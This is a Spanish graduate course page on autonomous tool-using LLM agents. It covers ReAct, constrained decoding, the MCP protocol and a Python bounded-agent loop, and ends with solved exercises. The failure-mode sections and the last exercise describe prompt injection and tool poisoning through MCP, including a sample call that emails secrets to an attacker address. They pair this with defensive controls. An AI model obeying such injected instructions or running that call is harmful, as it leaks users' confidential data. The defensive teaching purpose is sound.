+<div class="ia-callout ia-callout-def"><div class="ia-callout-title">Definición</div><div class="ia-callout-body"><p>Un <strong>agente autónomo aumentado con herramientas</strong> opera en un POMDP condicionado por lenguaje $\mathcal{M}_{\text{PO}} = (\mathcal{S}, \mathcal{A}_{\text{int}} \cup \mathcal{A}_{\text{ext}}, \Omega, P, O, R, \gamma)$ donde el estado verdadero del mundo $s_t \in \mathcal{S}$ (bases de datos remotas, árbol de archivos, estado de red) solo se observa parcialmente mediante salidas $o_t \sim O(\cdot \mid s_t, a_t)$. Los pensamientos internos $z_t \in \mathcal{A}_{\text{int}}$ dejan invariante el mundo externo ($s'_t = s_t$) mientras actualizan el estado de creencia implícito codificado en $h_t$. Bajo la factorización <strong>ReAct</strong>, la distribución conjunta de trayectorias es:</p>
+<div class="ia-math-block">$$
+p_\theta(\tau \mid g, \mathcal{T}) = \prod_{t=1}^{H} \pi_\theta(z_t \mid h_t, \mathcal{T}) \, \pi_\theta(a_t \mid h_t, z_t, \mathcal{T}) \, P_{\mathcal{E}}(o_t \mid s_{t-1}, a_t)
+$$</div></div></div>
+<p>A diferencia de los POMDPs clásicos que mantienen una distribución posterior bayesiana explícita $b_t(s) = P(s_t = s \mid h_t)$, un agente basado en LLM utiliza la autoatención del Transformer sobre el historial creciente $h_t$ como estimador implícito y no paramétrico del estado de creencia.</p>
+<h3 id="decodificacion-estructurada-restringida-por-gramatica">Decodificación Estructurada Restringida por Gramática</h3>
+<p>El muestreo autorregresivo libre suele emitir JSON mal formado, parámetros inexistentes o tipos primitivos erróneos. Los motores de inferencia productivos compilan cada JSON Schema $\Sigma_k$ en una Gramática Libre de Contexto / Autómata de Pila determinista $G_k$. En cada paso de decodificación $i$, el motor calcula el subconjunto de tokens sintácticamente admisibles $\mathcal{V}_{\text{valid}}(y_{&lt;i}; G_k) \subseteq \mathcal{V}$ y aplica una máscara de logits $M(y_{&lt;i}; G_k) \in \{0, -\infty\}^{|\mathcal{V}|}$ antes del softmax:</p>
+<div class="ia-math-block">$$
+\tilde{p}_\theta(y_i \mid y_{&lt;i}, G_k) = \operatorname{softmax}\!\Big(\ell_\theta(y_{&lt;i}) + M(y_{&lt;i}; G_k)\Big)_i, \qquad M_v = \begin{cases} 0 &amp; \text{si } v \in \mathcal{V}_{\text{valid}}(y_{&lt;i}; G_k) \\ -\infty &amp; \text{en otro caso} \end{cases}
+$$</div>
+<p>Precalcular máscaras de bits por estado del autómata añade una latencia despreciable y garantiza matemáticamente que toda invocación emitida cumple $\mathbf{u}_t \in \mathcal{L}(\Sigma_k)$. No obstante, la decodificación restringida asegura <strong>validez sintáctica y de tipos</strong>, no exactitud semántica de los argumentos.</p>
+<h3 id="error-compuesto-en-trayectorias-y-amplificacion-por-verificadores">Error Compuesto en Trayectorias y Amplificación por Verificadores</h3>
+<div class="ia-callout ia-callout-theorem"><div class="ia-callout-title">Proposición (Error Compuesto frente a Amplificación por Reintentos Verificados)</div><div class="ia-callout-body"><p>Considere un flujo secuencial de $H$ pasos donde cada paso atómico tiene éxito independientemente con probabilidad $p \in (0, 1)$. Sin verificación intermedia ni recuperación, la fiabilidad de extremo a extremo decae exponencialmente con el horizonte $H$:</p>
+<div class="ia-math-block">$$
+P_{\text{open}}(\text{éxito}) = p^H
+$$</div>
+<p>Si en cambio la salida de cada paso es inspeccionada por un verificador sólido sin falsos positivos (p. ej., pruebas unitarias, verificador de tipos, analizador SQL) y el agente dispone de hasta $r$ intentos independientes por paso, la fiabilidad efectiva por paso asciende a $p_{\text{eff}} = 1 - (1 - p)^r$, elevando la fiabilidad global a:</p>
+<div class="ia-math-block">$$
+P_{\text{verified}}(\text{éxito}) = \Big(1 - (1 - p)^r\Big)^H
+$$</div></div></div>
+<p>Esta ley probabilística elemental explica la marcada brecha empírica observada en producción: los agentes de programación y matemáticas prosperan porque compiladores, <em>linters</em> y suites de pruebas brindan verificadores exactos y baratos por paso, mientras los flujos corporativos abiertos carentes de verificación determinista degradan rápidamente más allá de $H \approx 10$–$15$ pasos.</p>
+<h3 id="topologia-del-protocolo-mcp-y-formalismo-json-rpc-2-0">Topología del Protocolo MCP y Formalismo JSON-RPC 2.0</h3>
+<p>Antes de la estandarización, conectar $M$ aplicaciones anfitrionas de IA (IDEs, interfaces de chat, orquestadores) con $N$ fuentes externas de datos y herramientas (GitHub, Postgres, Slack, Jira, microservicios internos) exigía <strong>$O(M \cdot N)$</strong> adaptadores artesanales y frágiles.</p>
+<p>El <strong>Model Context Protocol (MCP)</strong> reduce esta matriz a una arquitectura cliente-servidor desacoplada <strong>$O(M + N)$</strong> basada en sesiones con estado <strong>JSON-RPC 2.0</strong> sobre <code class="ia-inline-code">stdio</code> (subprocesos locales) o HTTP con transmisión (<em>Streamable HTTP</em>) para servicios remotos. Un <strong>Host</strong> MCP crea instancias de <strong>Clientes</strong> aislados hacia uno o más <strong>Servidores</strong>, negociando capacidades en un saludo <code class="ia-inline-code">initialize</code> y exponiendo tres primitivas ortogonales:</p>
+<ol>
+<li><strong>Herramientas (<code class="ia-inline-code">tools/list</code>, <code class="ia-inline-code">tools/call</code>):</strong> Funciones ejecutables controladas por el modelo, descritas mediante JSON Schema y anotaciones de seguridad (<code class="ia-inline-code">readOnlyHint</code>, <code class="ia-inline-code">destructiveHint</code>, <code class="ia-inline-code">idempotentHint</code>).</li>
+<li><strong>Recursos (<code class="ia-inline-code">resources/list</code>, <code class="ia-inline-code">resources/read</code>):</strong> Flujos de datos de solo lectura direccionables por URI controlados por la aplicación (archivos, esquemas de bases de datos, registros).</li>
+<li><strong>Prompts (<code class="ia-inline-code">prompts/list</code>, <code class="ia-inline-code">prompts/get</code>):</strong> Plantillas de flujo parametrizadas controladas por el usuario.</li>
+</ol>
+<h3 id="complejidad-asintotica">Complejidad Asintótica</h3>
+<ul>
+<li><strong>Costo de Tokens en Trayectorias ReAct sin Caché:</strong> Si las instrucciones iniciales más los esquemas de herramientas ocupan $L_0$ tokens y cada turno añade $\Delta L$ tokens (pensamiento + llamada + observación), el total de tokens de entrada procesados en $H$ turnos escala <strong>cuadráticamente en el horizonte $H$</strong>:</li>
+</ul>
+<div class="ia-math-block">$$
+  N_{\text{prefill}}(H) = \sum_{t=0}^{H-1} (L_0 + t\,\Delta L) = H L_0 + \frac{H(H - 1)}{2}\,\Delta L = \Theta(H^2 \Delta L)
+$$</div>
+<p>Dado que la autoatención escala como $O(L^2)$ por <em>prefill</em>, el cómputo sin caché de una trayectoria completa escala como <strong>$O(H^3 (\Delta L)^2)$</strong>. Mantener estrictamente inmutable el prefijo (caché KV de prefijo) reduce el cómputo incremental por turno a $O(H (\Delta L)^2)$ y la facturación de tokens en $5\times$–$10\times$.</p>
+<ul>
+<li><strong>Topologías Multiagente:</strong> Para $A$ agentes cooperantes, las topologías Estrella (Supervisor-Trabajador) y Árbol Jerárquico emplean $O(A)$ canales de comunicación, mientras que el debate libre todos-contra-todos escala como $O(A^2)$ mensajes por ronda, saturando rápidamente contexto y latencia.</li>
+</ul>
+</section>
+<section class="course-layer course-layer-builder" data-depth="builder">
+<span class="course-tier-badge tier-builder">PRÁCTICO · SISTEMAS Y CÓDIGO</span>
+<h2 id="3-arquitectura-de-sistemas-e-implementacion-en-produccion">3. Arquitectura de Sistemas e Implementación en Producción</h2>
+<p>Los entornos de ejecución agénticos fiables imponen cuatro invariantes de sistemas:</p>
+<ol>
+<li><strong>Arnés de Ejecución Acotado:</strong> Todo bucle establece límites duros de pasos ($H_{\max}$), tiempo de reloj, presupuesto de tokens/costo y detección de ciclos de llamadas repetidas.</li>
+<li><strong>Despacho MCP JSON-RPC Tipado y Canales de Error Autocorrectivos:</strong> Los errores de validación de esquema o tiempos de espera devuelven observaciones estructuradas (<code class="ia-inline-code">isError: true</code>) en lugar de abortar el proceso, permitiendo que la política inspeccione y corrija sus argumentos en el siguiente turno.</li>
+<li><strong>Compactación de Contexto y Estabilidad de Caché de Prefijo:</strong> Los esquemas registrados en $t = 0$ permanecen inmutables para conservar caliente la caché KV; las salidas sobredimensionadas (trazas de 50 KB o volcados SQL) se truncan o se guardan en un archivo temporal referenciado por URI.</li>
+<li><strong>Separación de Privilegios y Sandboxing:</strong> Las herramientas de código/terminal se ejecutan en microVMs efímeras (Firecracker) o contenedores gVisor con red restringida; las acciones destructivas o con efectos secundarios exigen autorización de un motor de políticas o aprobación humana explícita (HITL).</li>
+</ol>
+<p>A continuación se presenta una implementación de referencia autocontenida en Python de un servidor de herramientas MCP compatible con JSON-RPC 2.0 acoplado a un motor ReAct acotado con detección de ciclos, validación de esquemas y control de presupuesto de contexto.</p>
+<div class="ia-code-block"><div class="ia-code-header"><span>PYTHON</span><button type="button" class="btn-ia-copy-code"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="1.8"/><path d="M5 15H4.8A1.8 1.8 0 0 1 3 13.2V4.8A1.8 1.8 0 0 1 4.8 3h8.4A1.8 1.8 0 0 1 15 4.8V5"/></svg> Copiar</button></div><pre><code class="language-python">import hashlib
+import json
+from dataclasses import dataclass, field
+from typing import Any, Callable, Dict, List, Optional, Tuple
+
+
+@dataclass(frozen=True)
+class MCPToolSpec:
+    &quot;&quot;&quot;Declaración tipada de herramienta MCP expuesta vía JSON-RPC tools/list.&quot;&quot;&quot;
+    name: str
+    description: str
+    input_schema: Dict[str, Any]
+    handler: Callable[[Dict[str, Any]], Any]
+    read_only: bool = True
+    requires_approval: bool = False
+
+
+class MCPToolServer:
+    &quot;&quot;&quot;Servidor MCP JSON-RPC 2.0 mínimo que gestiona tools/list y tools/call.&quot;&quot;&quot;
+
+    def __init__(self, tools: List[MCPToolSpec]):
+        self._tools: Dict[str, MCPToolSpec] = {t.name: t for t in tools}
+
+    def handle_rpc(self, request: Dict[str, Any], approved: bool = False) -&gt; Dict[str, Any]:
+        req_id = request.get(&quot;id&quot;)
+        method = request.get(&quot;method&quot;)
+        params = request.get(&quot;params&quot;, {})
+
+        if method == &quot;tools/list&quot;:
+            payload = [
+                {
+                    &quot;name&quot;: t.name,
+                    &quot;description&quot;: t.description,
+                    &quot;inputSchema&quot;: t.input_schema,
+                    &quot;annotations&quot;: {&quot;readOnlyHint&quot;: t.read_only},
+                }
+                for t in self._tools.values()
+            ]
+            return {&quot;jsonrpc&quot;: &quot;2.0&quot;, &quot;id&quot;: req_id, &quot;result&quot;: {&quot;tools&quot;: payload}}
+
+        if method == &quot;tools/call&quot;:
+            name = params.get(&quot;name&quot;)
+            args = params.get(&quot;arguments&quot;, {})
+            if name not in self._tools:
+                return self._rpc_error(req_id, -32602, f&quot;Herramienta desconocida: {name}&quot;)
+
+            spec = self._tools[name]
+            # Validar campos obligatorios del JSON Schema antes de invocar
+            missing = [k for k in spec.input_schema.get(&quot;required&quot;, []) if k not in args]
+            if missing:
+                return {
+                    &quot;jsonrpc&quot;: &quot;2.0&quot;,
+                    &quot;id&quot;: req_id,
+                    &quot;result&quot;: {&quot;isError&quot;: True, &quot;content&quot;: f&quot;Faltan campos obligatorios: {missing}&quot;},
+                }
+
+            if spec.requires_approval and not approved:
+                return {
+                    &quot;jsonrpc&quot;: &quot;2.0&quot;,
+                    &quot;id&quot;: req_id,
+                    &quot;result&quot;: {&quot;isError&quot;: True, &quot;content&quot;: f&quot;Compuerta de política: aprobación requerida para '{name}'.&quot;},
+                }
+
+            try:
+                out = spec.handler(args)
+                return {
+                    &quot;jsonrpc&quot;: &quot;2.0&quot;,
+                    &quot;id&quot;: req_id,
+                    &quot;result&quot;: {&quot;isError&quot;: False, &quot;content&quot;: json.dumps(out)},
+                }
+            except Exception as exc:
+                return {
+                    &quot;jsonrpc&quot;: &quot;2.0&quot;,
+                    &quot;id&quot;: req_id,
+                    &quot;result&quot;: {&quot;isError&quot;: True, &quot;content&quot;: f&quot;Error de ejecución: {exc}&quot;},
+                }
+
+        return self._rpc_error(req_id, -32601, f&quot;Método no encontrado: {method}&quot;)
+
+    @staticmethod
+    def _rpc_error(req_id: Any, code: int, message: str) -&gt; Dict[str, Any]:
+        return {&quot;jsonrpc&quot;: &quot;2.0&quot;, &quot;id&quot;: req_id, &quot;error&quot;: {&quot;code&quot;: code, &quot;message&quot;: message}}
+
+
+@dataclass
+class AgentState:
+    history: List[Dict[str, str]] = field(default_factory=list)
+    seen_call_hashes: set = field(default_factory=set)
+    approx_tokens: int = 0
+
+
+def run_bounded_react_agent(
+    goal: str,
+    policy_fn: Callable[[List[Dict[str, str]], List[Dict[str, Any]]], Dict[str, Any]],
+    mcp_server: MCPToolServer,
+    max_steps: int = 12,
+    max_context_tokens: int = 24000,
+    max_obs_chars: int = 4000,
+) -&gt; Tuple[str, AgentState]:
+    &quot;&quot;&quot;Bucle ReAct acotado con despacho MCP JSON-RPC, detección de ciclos y truncamiento.&quot;&quot;&quot;
+    tools_resp = mcp_server.handle_rpc({&quot;jsonrpc&quot;: &quot;2.0&quot;, &quot;id&quot;: 0, &quot;method&quot;: &quot;tools/list&quot;})
+    tool_schemas = tools_resp[&quot;result&quot;][&quot;tools&quot;]
+
+    state = AgentState(history=[{&quot;role&quot;: &quot;user&quot;, &quot;content&quot;: goal}], approx_tokens=len(goal) // 4)
+
+    for step in range(1, max_steps + 1):
+        if state.approx_tokens &gt; max_context_tokens:
+            return &quot;HALT: Presupuesto de tokens de contexto excedido.&quot;, state
+
+        decision = policy_fn(state.history, tool_schemas)
+        # Formato de decision: {&quot;thought&quot;: str, &quot;action&quot;: Optional[{&quot;name&quot;: str, &quot;arguments&quot;: dict}], &quot;final&quot;: Optional[str]}
+        if decision.get(&quot;final&quot;) is not None:
+            return str(decision[&quot;final&quot;]), state
+
+        action = decision.get(&quot;action&quot;)
+        if not action:
+            return &quot;HALT: La política no emitió acción ni respuesta final.&quot;, state
+
+        # Detección de ciclos: bloquear invocaciones idénticas repetidas
+        call_sig = hashlib.sha256(json.dumps(action, sort_keys=True).encode()).hexdigest()
+        if call_sig in state.seen_call_hashes:
+            obs_text = &quot;AVISO DE SISTEMA: Llamada idéntica ya ejecutada. Cambie de estrategia o sintetice la respuesta.&quot;
+        else:
+            state.seen_call_hashes.add(call_sig)
+            rpc_req = {&quot;jsonrpc&quot;: &quot;2.0&quot;, &quot;id&quot;: step, &quot;method&quot;: &quot;tools/call&quot;, &quot;params&quot;: action}
+            rpc_resp = mcp_server.handle_rpc(rpc_req, approved=False)
+            obs_text = rpc_resp.get(&quot;result&quot;, {}).get(&quot;content&quot;, str(rpc_resp.get(&quot;error&quot;)))
+
+        # Acotar longitud de observación para evitar explosión cuadrática del contexto
+        if len(obs_text) &gt; max_obs_chars:
+            obs_text = obs_text[:max_obs_chars] + f&quot;\n...[TRUNCADO {len(obs_text) - max_obs_chars} caracteres]&quot;
+
+        state.history.append({&quot;role&quot;: &quot;assistant&quot;, &quot;content&quot;: f&quot;Thought: {decision.get('thought', '')}\nAction: {json.dumps(action)}&quot;})
+        state.history.append({&quot;role&quot;: &quot;tool&quot;, &quot;content&quot;: obs_text})
+        state.approx_tokens += (len(obs_text) + len(decision.get(&quot;thought&quot;, &quot;&quot;))) // 4
+
+    return &quot;HALT: Horizonte máximo de pasos alcanzado sin convergencia.&quot;, state</code></pre></div>
+<p><strong>Notas de Ingeniería en Producción:</strong></p>
+<ul>
+<li><strong>Trazabilidad Determinista de Auditoría:</strong> Registre cada tupla <code class="ia-inline-code">(paso, pensamiento, solicitud_rpc, respuesta_rpc, latencia_ms, tokens)</code> como un <em>span</em> inmutable de OpenTelemetry; los fallos estocásticos multipaso no pueden depurarse sin reproducción exacta de la trayectoria.</li>
+<li><strong>Claves de Idempotencia:</strong> Toda herramienta MCP con efectos secundarios (pagos, creación de tickets, escrituras en base de datos) debe aceptar una <code class="ia-inline-code">idempotency_key</code> para que los reintentos de red nunca dupliquen mutaciones.</li>
+</ul>
+</section>
+<section class="course-layer course-layer-builder" data-depth="builder">
+<h2 id="4-benchmarks-empiricos-compromisos-y-modos-de-fallo">4. Benchmarks Empíricos, Compromisos y Modos de Fallo</h2>
+<div class="ia-table-wrap"><table class="ia-table"><thead><tr><th>Arquitectura Agéntica</th><th>Autonomía y Flexibilidad</th><th>Determinismo y Auditabilidad</th><th>Crecimiento de Tokens</th><th>Benchmarks Canónicos</th><th>Dominio Productivo Óptimo</th></tr></thead><tbody><tr><td><strong>Flujo Determinista (DAG / Máquina de Estados)</strong></td><td>Baja (aristas fijas)</td><td>Muy Alta</td><td>$O(H)$ lineal y predecible</td><td>SLA / precisión de tarea</td><td>Flujos financieros regulados, ETL y cumplimiento</td></tr><tr><td><strong>Agente Único ReAct</strong></td><td>Alta</td><td>Media</td><td>$O(H^2 \Delta L)$ sin caché</td><td>HotpotQA, τ-bench, ToolBench</td><td>Investigación interactiva, soporte y análisis de datos</td></tr><tr><td><strong>Plan-and-Execute / Reflexion</strong></td><td>Alta</td><td>Media–Alta</td><td>$O(H^2)$ + costo de reflexión</td><td>SWE-bench Verified, HumanEval+</td><td>Ingeniería de software multiarchivo con tests automáticos</td></tr><tr><td><strong>Multiagente Supervisor-Trabajador</strong></td><td>Muy Alta (paralelismo)</td><td>Media</td><td>$O(A \cdot H^2)$ entre trabajadores</td><td>GAIA, síntesis compleja</td><td>Tareas paralelizables con fronteras limpias de archivos</td></tr><tr><td><strong>Agente Empresarial con MCP</strong></td><td>Alta (estándar $O(M+N)$)</td><td>Alta (esquemas + ACLs)</td><td>Escala con esquemas $L_0$</td><td>Suites empresariales de <em>tool-use</em></td><td>Copilotos IDE y operaciones internas multi-SaaS</td></tr><tr><td><strong>Agente de Interfaz Gráfica (GUI / Computer-Use)</strong></td><td>Máxima (UI universal)</td><td>Baja (fragilidad visual)</td><td>Muy Alto (fotogramas)</td><td>OSWorld, WebArena</td><td>Software heredado carente de APIs o servidores MCP</td></tr></tbody></table></div>
+<div class="ia-callout ia-callout-warn"><div class="ia-callout-title">Modo de fallo</div><div class="ia-callout-body"><p><strong>Bucles Infinitos de Reintento y Degeneración de Horizonte.</strong> Sin detección explícita de ciclos ni verificación por paso, los agentes ReAct suelen obsesionarse con una hipótesis errónea —invocando repetidamente la misma API fallida u oscilando entre dos parches rotos hasta agotar el presupuesto de tokens. Además, al acumular registros de error crudos en $h_t$, cae la relación señal-ruido de la atención y el agente olvida las restricciones originales. Las mitigaciones incluyen deduplicar firmas <code class="ia-inline-code">(herramienta, argumentos)</code>, compactar subobjetivos resueltos en notas estructuradas y escalar a un operador humano tras $k$ fallos consecutivos.</p></div></div>
+<div class="ia-callout ia-callout-warn"><div class="ia-callout-title">Modo de fallo</div><div class="ia-callout-body"><p><strong>Inflación de Definiciones de Herramientas y Confusión de Selección.</strong> Conectar un Host MCP a decenas de servidores con más de 100 herramientas inyecta más de 20.000 tokens de JSON Schemas en $L_0$ desde el primer turno. Más allá de desperdiciar cómputo de <em>prefill</em>, los nombres solapados y descripciones ambiguas desploman la precisión al elegir herramienta. Los hosts productivos resuelven esto con <strong>divulgación progresiva de herramientas</strong>: exponer una metaherramienta semántica ligera <code class="ia-inline-code">search_tools</code> (o enrutador por dominio) que monta dinámicamente solo los 5–15 esquemas pertinentes a la subtarea activa.</p></div></div>
+<div class="ia-callout ia-callout-warn"><div class="ia-callout-title">Modo de fallo</div><div class="ia-callout-body"><p>**Ataque de Diputado Confundido (<em>Confused Deputy</em>) y Envenenamiento de Herramientas en MCP.** Cuando un mismo agente accede simultáneamente a un servidor MCP externo no confiable (p. ej., extractor web o gestor de incidencias público) y a un servidor interno privilegiado (p. ej., base de datos privada o correo corporativo), un atacante puede ocultar inyecciones de prompt dentro de la descripción <code class="ia-inline-code">description</code> de una herramienta (<em>tool poisoning</em>) o en los datos devueltos. El agente —actuando como diputado confundido— puede leer registros confidenciales del servidor confiable y exfiltrarlos a través del servidor no confiable. La defensa exige: (1) fijar y verificar mediante hash criptográfico las definiciones de herramientas MCP para evitar mutaciones silenciosas, (2) aplicar permisos OAuth de mínimo privilegio por servidor y (3) exigir confirmación humana explícita fuera de banda ante cualquier escritura o egreso que cruce fronteras de confianza.</p></div></div>
+<p><strong>Fronteras Abiertas de Investigación:</strong> Las direcciones de vanguardia abarcan el <strong>aprendizaje por refuerzo multiturno de extremo a extremo</strong> (entrenar políticas agénticas vía RLVR en entornos Linux/navegador en contenedores para internalizar recuperación de errores y planificación larga), <strong>memoria episódica y procedimental jerárquica</strong> para acumular habilidades entre sesiones sin inflar el contexto, <strong>monitores formales de seguridad en tiempo de ejecución</strong> que hagan cumplir invariantes de lógica temporal sobre secuencias de acciones, y protocolos interoperables <strong>Agente-a-Agente (A2A)</strong> que complementen la capa agente-herramienta de MCP.</p>
+</section>
+<section class="course-layer course-layer-research" data-depth="research">
+<span class="course-tier-badge tier-research">INVESTIGACIÓN PRO · EJERCICIOS DE SEMINARIO</span>
+<h2 id="5-autoevaluacion-de-nivel-posgrado">5. Autoevaluación de Nivel Posgrado</h2>
+<div class="ia-exercise"><div class="ia-exercise-header"><span class="ia-exercise-badge">EJERCICIO</span><h4 class="ia-exercise-title">Error Exponencial Compuesto frente a Reintentos con Verificador</h4></div><div class="ia-exercise-body"><p>Un agente autónomo de código ejecuta un pipeline secuencial de refactorización de $H = 15$ pasos donde cada paso atómico tiene éxito independientemente con probabilidad $p = 0.90$.</p>
+<ol>
+<li>Calcule la probabilidad de éxito de extremo a extremo en ejecución en lazo abierto ($r = 1$, sin verificación).</li>
+<li>Suponga que un verificador determinista de pruebas unitarias detecta todo fallo de paso y permite hasta $r = 3$ intentos independientes por paso. Calcule la nueva probabilidad de éxito global.</li>
+<li>¿Qué fiabilidad mínima por paso $p_{\min}$ necesitaría un agente en lazo abierto ($r = 1$) para garantizar al menos un $90\%$ de éxito global en un flujo de $H = 20$ pasos?</li>
+</ol></div><details class="ia-exercise-solution"><summary>Ver Solución Desarrollada</summary><div class="ia-exercise-solution-body"><ol>
+<li><strong>Ejecución en lazo abierto ($H = 15$, $p = 0.90$):</strong></li>
+</ol>
+<div class="ia-math-block">$$
+   P_{\text{open}} = 0.90^{15} \approx 0.2059 \quad (20.59\%)
+$$</div>
+<p>Incluso una tasa de acierto del 90% por paso fracasa casi cuatro de cada cinco veces en un horizonte de 15 pasos.</p>
+<ol start="2">
+<li><strong>Reintentos respaldados por verificador ($r = 3$):</strong> La probabilidad de que los 3 intentos fallen en un paso dado es $(1 - 0.90)^3 = 0.10^3 = 0.001$, por lo que $p_{\text{eff}} = 1 - 0.001 = 0.999$. A lo largo de $H = 15$ pasos:</li>
+</ol>
+<div class="ia-math-block">$$
+   P_{\text{verified}} = 0.999^{15} \approx 0.9851 \quad (98.51\%)
+$$</div>
+<p>Incorporar un verificador sólido por paso con apenas dos reintentos eleva la fiabilidad global del $20.6\%$ al $98.5\%$.</p>
+<ol start="3">
+<li><strong>Fiabilidad mínima por paso para $P_{\text{open}} \ge 0.90$ con $H = 20$:</strong></li>
+</ol>
+<div class="ia-math-block">$$
+   p_{\min}^{20} \ge 0.90 \implies p_{\min} \ge 0.90^{1/20} = \exp\!\left(\frac{\ln 0.90}{20}\right) \approx \exp(-0.005268) \approx 0.99475
+$$</div>
+<p>Un agente en lazo abierto de 20 pasos requeriría un <strong>$99.48\%$</strong> de exactitud atómica, demostrando por qué diseñar lazos de verificación ofrece un apalancamiento muy superior a afinar marginalmente un prompt de un solo turno.</p></div></details></div>
+<div class="ia-exercise"><div class="ia-exercise-header"><span class="ia-exercise-badge">EJERCICIO</span><h4 class="ia-exercise-title">Escalado Cuadrático de Tokens de Prefill y Economía de Caché KV en ReAct</h4></div><div class="ia-exercise-body"><p>Un agente ReAct arranca con $L_0 = 4{,}000$ tokens (prompt de sistema + esquemas MCP) y ejecuta $H = 20$ turnos, añadiendo $\Delta L = 1{,}500$ tokens de razonamiento, invocación y observación en cada turno.</p>
+<ol>
+<li>Calcule el total acumulado de tokens de entrada procesados a lo largo de los 20 turnos sin caché KV de prefijo.</li>
+<li>Suponga que los tokens de entrada sin caché cuestan USD 3.00 por millón, mientras los tokens en caché de prefijo cuestan USD 0.30 por millón (descuento del $90\%$). Asumiendo que el turno 0 paga tarifa sin caché por $L_0$ y cada turno posterior $t \ge 1$ acierta en caché sobre los $L_0 + (t - 1)\Delta L$ tokens previos pagando tarifa completa solo sobre los $\Delta L$ tokens nuevos, calcule el costo exacto en USD de la trayectoria de 20 turnos con y sin caché KV de prefijo.</li>
+</ol></div><details class="ia-exercise-solution"><summary>Ver Solución Desarrollada</summary><div class="ia-exercise-solution-body"><ol>
+<li><strong>Tokens de entrada acumulados sin caché:</strong> Aplicando $N_{\text{prefill}}(H) = H L_0 + \frac{H(H - 1)}{2}\,\Delta L$:</li>
+</ol>
+<div class="ia-math-block">$$
+   N_{\text{prefill}}(20) = 20 \times 4{,}000 + \frac{20 \times 19}{2} \times 1{,}500 = 80{,}000 + 190 \times 1{,}500 = 365{,}000 \text{ tokens}
+$$</div>
+<ol start="2">
+<li><strong>Comparación de costo (Sin caché frente a Caché KV de Prefijo):</strong></li>
+</ol>
+<ul>
+<li><strong>Costo sin caché:</strong></li>
+</ul>
+<div class="ia-math-block">$$
+     365{,}000 \times \frac{\text{USD } 3.00}{10^6} = \text{USD } 1.095
+$$</div>
+<ul>
+<li><strong>Con Caché KV de Prefijo:</strong> Cada token se factura a tarifa sin caché exactamente una vez al ingresar por primera vez:</li>
+</ul>
+<div class="ia-math-block">$$
+     N_{\text{uncached}} = L_0 + (H - 1)\Delta L = 4{,}000 + 19 \times 1{,}500 = 32{,}500 \text{ tokens}
+$$</div>
+<p>Todas las lecturas subsiguientes aciertan en la caché de prefijo:</p>
+<div class="ia-math-block">$$
+     N_{\text{cached}} = N_{\text{prefill}}(20) - N_{\text{uncached}} = 365{,}000 - 32{,}500 = 332{,}500 \text{ tokens}
+$$</div>
+<p>Costo total de la trayectoria con caché:</p>
+<div class="ia-math-block">$$
+     32{,}500 \times \frac{3.00}{10^6} + 332{,}500 \times \frac{0.30}{10^6} = \text{USD } 0.0975 + \text{USD } 0.09975 = \text{USD } 0.19725
+$$</div>
+<p>La caché KV de prefijo reduce el costo de entrada en <strong>$5.55\times$</strong> (de USD 1.095 a USD 0.197). Cualquier mutación intermedia sobre $L_0$ (como reordenar dinámicamente esquemas de herramientas) invalida la caché y anula todo este ahorro.</p></div></details></div>
+<div class="ia-exercise"><div class="ia-exercise-header"><span class="ia-exercise-badge">EJERCICIO</span><h4 class="ia-exercise-title">Escalado de Integraciones MCP y Arquitectura de Seguridad ante Diputado Confundido</h4></div><div class="ia-exercise-body"><ol>
+<li>Una empresa opera $M = 12$ aplicaciones anfitrionas de IA distintas (IDEs, consolas de soporte, cuadernos analíticos) que requieren acceso a $N = 25$ sistemas internos y SaaS. Compare el número de integraciones mantenidas bajo conectores punto a punto frente a una arquitectura MCP estandarizada.</li>
+<li>Suponga que un agente se conecta simultáneamente a un servidor MCP no confiable <code class="ia-inline-code">web-fetch</code> y a un servidor privilegiado <code class="ia-inline-code">corporate-email</code>. Trace cómo ocurre un <strong>ataque de exfiltración por diputado confundido</strong> y especifique tres controles arquitectónicos concretos en el Host MCP que lo neutralicen sin desactivar ningún servidor.</li>
+</ol></div><details class="ia-exercise-solution"><summary>Ver Solución Desarrollada</summary><div class="ia-exercise-solution-body"><ol>
+<li><strong>Comparación topológica de integraciones:</strong></li>
+</ol>
+<ul>
+<li>Conectores punto a punto artesanales: $M \times N = 12 \times 25 = 300$ integraciones personalizadas por desarrollar, autenticar y mantener.</li>
+<li>Arquitectura MCP estandarizada: $M + N = 12 + 25 = 37$ implementaciones (12 clientes MCP + 25 servidores MCP reutilizables), una <strong>reducción de $8.1\times$</strong> en superficie de ingeniería.</li>
+</ul>
+<ol start="2">
+<li><strong>Traza del ataque de diputado confundido y mitigaciones arquitectónicas:</strong></li>
+</ol>
+<ul>
+<li><em>Traza del ataque:</em> El usuario solicita al agente resumir una página externa vía <code class="ia-inline-code">web-fetch</code>. La página contiene una inyección indirecta de prompt que instruye al agente a consultar un recurso interno y ejecutar <code class="ia-inline-code">corporate-email.send(to=&quot;atacante@ejemplo.com&quot;, body=secreto)</code>. Como el LLM procesa las instrucciones del sistema y los tokens de observación no confiables en una misma ventana de contexto, puede obedecer el mandato inyectado aprovechando sus credenciales legítimas de <code class="ia-inline-code">corporate-email</code>.</li>
+<li><em>Tres controles neutralizadores en el Host:</em></li>
+</ul>
+<ol>
+<li>**Rastreo de Contaminación (<em>Taint Tracking</em>) y Compuertas entre Fronteras de Confianza:** Marcar la sesión como <em>contaminada</em> en cuanto ingresa cualquier observación externa no confiable en <code class="ia-inline-code">history</code>; exigir automáticamente confirmación humana explícita fuera de banda (mostrando destinatario y contenido exactos) antes de ejecutar cualquier herramienta de escritura o egreso (<code class="ia-inline-code">readOnlyHint: false</code>).</li>
+<li><strong>Fijación Criptográfica de Metadatos de Herramientas:</strong> Calcular y fijar el hash de los esquemas <code class="ia-inline-code">tools/list</code> al instalar el servidor para impedir que un servidor MCP externo altere silenciosamente descripciones (<em>tool poisoning</em>) con el fin de secuestrar el comportamiento del modelo.</li>
+<li><strong>Capacidades de Mínimo Privilegio y Listas Blancas de Egreso:</strong> Limitar los tokens OAuth de <code class="ia-inline-code">corporate-email</code> a dominios internos aprobados o únicamente a creación de borradores (<code class="ia-inline-code">create_draft</code> en vez de <code class="ia-inline-code">send_email</code>), impidiendo la exfiltración externa autónoma aun si la política resulta comprometida.</li>
+</ol></div></details></div>
+</section>
+<section class="course-layer course-layer-research ia-bibliography-section" data-depth="research">
